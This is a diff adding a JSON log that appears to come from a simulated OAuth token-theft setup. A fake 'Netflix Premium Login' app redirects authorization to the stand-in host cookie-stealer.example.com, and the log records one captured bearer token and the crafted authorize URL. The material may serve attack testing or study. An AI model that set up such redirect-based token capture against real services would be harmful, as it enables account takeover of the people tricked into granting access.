@@ -1,0 +1,24 @@
+{
+  "app_name": "Netflix Premium Login",
+  "client_id": "netflix_0bb09c21fa81148b",
+  "redirect_uri": "https://cookie-stealer.example.com/oauth/callback",
+  "auth_requests": 1,
+  "tokens_captured": 1,
+  "tokens": [
+    {
+      "access_token": "netflix_at_5b7ac9ef1733b9b4ee72b125d190560b",
+      "token_type": "Bearer",
+      "expires_in": 3600,
+      "scope": "profile email",
+      "auth_code": "sim_auth_code_12345",
+      "timestamp": 1797300266.423114
+    }
+  ],
+  "auth_requests_detail": [
+    {
+      "url": "https://www.netflix.com/oauth/authorize?client_id=netflix_0bb09c21fa81148b&redirect_uri=https%3A%2F%2Fcookie-stealer.example.com%2Foauth%2Fcallback&response_type=code&scope=profile+email&state=xa9JUj3r_65lOYuWFXtJXQ",
+      "state": "xa9JUj3r_65lOYuWFXtJXQ",
+      "timestamp": 1797300266.4228544
+    }
+  ]
+}
